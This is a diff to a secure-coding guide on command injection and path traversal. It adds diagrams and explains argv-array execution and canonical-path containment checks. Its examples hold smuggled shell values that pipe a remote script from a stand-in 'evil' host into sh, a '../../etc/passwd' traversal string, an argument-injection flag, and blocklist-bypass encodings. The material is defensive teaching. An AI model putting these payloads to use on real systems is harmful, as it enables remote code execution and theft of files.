@@ -6,6 +6,21 @@ A shell is a tiny programming language that reads a string as source code. A fil
 
 Picture two features that ship in the same afternoon. The first is a "convert my upload to PDF" button, and the fastest way to build it is `exec('libreoffice --convert-to pdf ' + filename)`. The second is a "download your report" link, and the fastest way to build it is `fs.readFile(path.join(reportsDir, req.query.name))`. Both look like plumbing — take a string, hand it to an API, done. Neither is plumbing. The first hands a string to `/bin/sh`, which will happily treat `; curl evil.sh | sh` appended to a filename as a second command. The second hands a string to the filesystem's path resolver, which will happily treat `../../../../etc/passwd` as "go up four directories, then read `/etc/passwd`" — a perfectly legal route through the tree that has nothing to do with the reports directory.
 
+```mermaid
+sequenceDiagram
+    participant U as Attacker-controlled filename
+    participant App as Application code
+    participant Shell as /bin/sh
+
+    U->>App: filename = "report.docx, curl evil.sh | sh"
+    App->>Shell: exec("libreoffice --convert-to pdf " + filename)
+    Shell->>Shell: tokenizes the string, sees two commands
+    Shell->>Shell: runs the libreoffice conversion
+    Shell->>Shell: runs curl evil.sh | sh
+```
+
+*The shell doesn't know `filename` was meant to be one opaque value — it just sees more syntax to parse.*
+
 Neither fix is "add validation." The fix is the same structural move this whole guide keeps making: **stop asking the interpreter to parse a mixed string of structure and data, and instead give it structure and data on channels it cannot recombine.** For the shell, that channel already exists — it's called `argv`, the array the operating system hands to a new process, and it exists specifically so you never have to ask a shell to re-derive it from a string. For the filesystem there's no equivalent "prepared statement" API, so the discipline is procedural instead of structural: resolve the string to its one true canonical location, then mechanically check that location is inside the box you meant, every single time, before you touch it. Command injection and path traversal are the same interpreter-boundary bug wearing two different sinks, and this lesson closes both with the same instinct — hand off the least amount of interpretive power you possibly can, and verify what's left.
 
 ## What's actually happening
@@ -28,6 +43,17 @@ Neither fix is "add validation." The fix is the same structural move this whole 
 `exec('libreoffice --convert-to pdf ' + filename)` with `filename = "report.docx; curl http://evil/x.sh | sh"` runs the conversion *and* pipes a remote script into a shell, because the shell doesn't know or care that `filename` was supposed to be one opaque value — by the time it sees the string, "opaque value" isn't a concept the shell has. Trying to blocklist your way out (strip `;`, strip `|`, strip backticks) is the same losing game as blocklist validation anywhere else in this guide: the set of shell metacharacters differs by shell (`bash` vs `dash` vs `cmd.exe` vs PowerShell all disagree), and there is always one more encoding (`${IFS}` for space, `$'\x3b'` for `;`) that a hand-rolled filter didn't anticipate.
 
 **Argv-array execution.** The actual OS primitive underneath all of this is `execve(path, argv[], envp[])` — a syscall that takes a program path and an *already-split* array of argument strings. No shell is invoked, no string is tokenized, no grammar is applied. `child_process.execFile()`/`spawn()` in Node (with the default `shell: false`), `subprocess.run([...])` in Python (`shell=False` is the default — the vulnerable form requires you to opt in with `shell=True`), `exec.Command(name, args...)` in Go, and `new ProcessBuilder(List<String>)` in Java all call this primitive directly. When you pass `["libreoffice", "--convert-to", "pdf", filename]` as an array, the value `"report.docx; curl http://evil/x.sh | sh"` arrives at the target program as one literal argument — `argv[3]`, byte-for-byte, semicolon and all — because there is no shell left in the picture to notice the semicolon means anything. This is exactly the parameterization move from L04, generalized: `execve`'s argv array is the process-execution analog of a SQL prepared statement's bind parameters. The interpreter receives *which program to run and how many arguments it has* as structure, and *the bytes of each argument* as data, on two channels it cannot recombine — there's no syntax position in `argv[]` where a data value can suddenly become a new instruction, because argv isn't parsed at all.
+
+```mermaid
+flowchart TD
+    A["User-supplied filename<br/>contains shell metacharacters"] --> B{"How is the value handed to the OS?"}
+    B -->|"string-concatenated into one command"| C["exec() spawns /bin/sh -c string"]
+    C --> D["shell tokenizes the string,<br/>metacharacters become syntax"]
+    B -->|"passed as an argv[] array element"| E["execFile()/spawn() calls execve directly"]
+    E --> F["value arrives as one literal argv element,<br/>no shell involved"]
+```
+
+*Same untrusted value, two different channels — only one gives an interpreter a chance to reparse it.*
 
 One adjacent trap worth naming here because it survives the fix above: **argument injection**. Even with a perfect argv array, if user input becomes an entire argument and that argument happens to start with `-`, the *target program* (not the shell) may interpret it as a flag rather than data — `git log --format=%H -- "$userInput"` where userInput is `--upload-pack=touch /tmp/pwned` can still misbehave in older/misconfigured tools, because argument parsing inside the target program is a separate interpreter with its own rules. The convention that closes this is the `--` separator (`git log -- "$userInput"`), which tells well-behaved CLI parsers "everything after this is positional data, not a flag" — worth checking that your allowlisted programs honor it.
 
@@ -54,6 +80,21 @@ Even once you resolve dot-segments, you haven't necessarily reached the *true* t
 5. Check containment on the **canonical** result, and check it correctly: `resolved === canonicalRoot || resolved.startsWith(canonicalRoot + pathSeparator)`. The trailing-separator half of that check is not optional — `startsWith(canonicalRoot)` alone lets `/var/app/data-secret/x` pass a root check for `/var/app/data`, because `data-secret` starts with the string `data`.
 6. On failure, reject with a generic error. Do not echo the resolved (or rejected) path back to the caller — that's a small information-disclosure leak that helps an attacker map your filesystem layout across repeated attempts.
 7. Only after containment holds, perform the actual `open`/`read`/`write`/`stat`. Don't let any code path skip straight from "user gave me a string" to "I opened a file" without passing through this function.
+
+```mermaid
+flowchart TD
+    A["User-supplied path"] --> B{"Structurally impossible?<br/>(non-string, null byte, empty)"}
+    B -->|"yes"| R1["Reject"]
+    B -->|"no"| C{"Bare filename expected,<br/>but contains a separator?"}
+    C -->|"yes"| R1
+    C -->|"no"| D["Resolve against ALLOWED_ROOT"]
+    D --> E["realpath the candidate<br/>(follow symlinks, resolve dot-segments)"]
+    E --> F{"Canonical result inside<br/>canonical root?"}
+    F -->|"no"| R2["Reject with a generic error"]
+    F -->|"yes"| G["Perform open/read/write/stat"]
+```
+
+*Canonicalize first, then check containment on the resolved result — never on the string the caller sent.*
 
 ## Produce the artifact
 
